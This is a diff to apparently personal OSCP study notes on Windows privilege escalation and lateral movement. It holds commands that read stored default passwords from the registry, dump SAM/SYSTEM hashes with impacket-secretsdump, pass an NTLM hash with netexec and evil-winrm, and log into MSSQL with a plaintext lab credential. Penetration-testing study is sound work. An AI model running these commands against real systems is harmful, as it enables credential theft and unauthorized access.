@@ -362,6 +362,9 @@ winpeas tool
 whoami /priv
 ---> impersonate tool:  https://github.com/WDavid404/OSCP/issues/5#issuecomment-2036484319
 
+runas tools
+--> https://github.com/WDavid404/OSCP/issues/5#issuecomment-2271228147
+
 systeminfo
 net user
 net localgroup administrator
@@ -517,18 +520,20 @@ To get password info:
 # FOR DEFAULT PASSWORD
 (Get-ItemProperty -Path "HKLM:SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name DefaultPassword -ErrorAction SilentlyContinue).DefaultPassword
 ```
+
 4. we can also search SAM, SYSTEM file under windows/system32 folder
-then, crack them -→  `impacket-secretsdump -sam SAM -system SYSTEM LOCAL`
+then, crack them --> 
+`impacket-secretsdump -sam SAM -system SYSTEM LOCAL`
 
 THEN, Lateral movement 
 check whether credetial info are avaible for lateral movement:           
-`netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' 
+`netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' (--local-auth)
 ` 
 login via winrm          
 `evil-winrm  -H 4979d69d4ca66955c075c41cf45f24dc -u tom_admin  -i 10.10.167.140
 ` 
  login to MSSQL server:
-`impacket-mssqlclient oscp.exam/sql_svc:Dolphin1@10.10.209.148 -windows-auth `
+`impacket-mssqlclient oscp.exam/sql_svc:Dolphin1@10.10.209.148 --windows-auth `
 
 5. Run as administrator
 Using PsExec, PsExec.exe, Runas, Invoke-RunasCs.ps1
